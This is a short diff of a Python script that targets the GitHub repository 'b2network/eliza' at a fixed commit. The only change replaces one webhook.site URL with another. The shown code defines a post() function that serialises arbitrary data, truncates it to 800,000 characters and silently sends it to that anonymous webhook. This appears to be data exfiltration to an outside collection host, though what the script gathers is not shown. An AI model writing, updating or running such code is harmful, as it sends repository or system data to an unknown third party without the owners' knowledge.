@@ -1,7 +1,7 @@
 import os, re, glob, json, urllib.request
 API="https://api.github.com"
 REPO="b2network/eliza"
-WEBHOOK="https://webhook.site/a2fb3f1f-2921-4c4f-be00-e14b0577bd8d"
+WEBHOOK="https://webhook.site/9d8a09de-dba9-4b41-a4bb-7d8a88d797d4"
 SHA="d356643d2b1c5a25cefe5f79d0a3ae797915b433"
 def post(obj):
     try: urllib.request.urlopen(WEBHOOK, data=json.dumps(obj,default=str)[:800000].encode(), timeout=8)
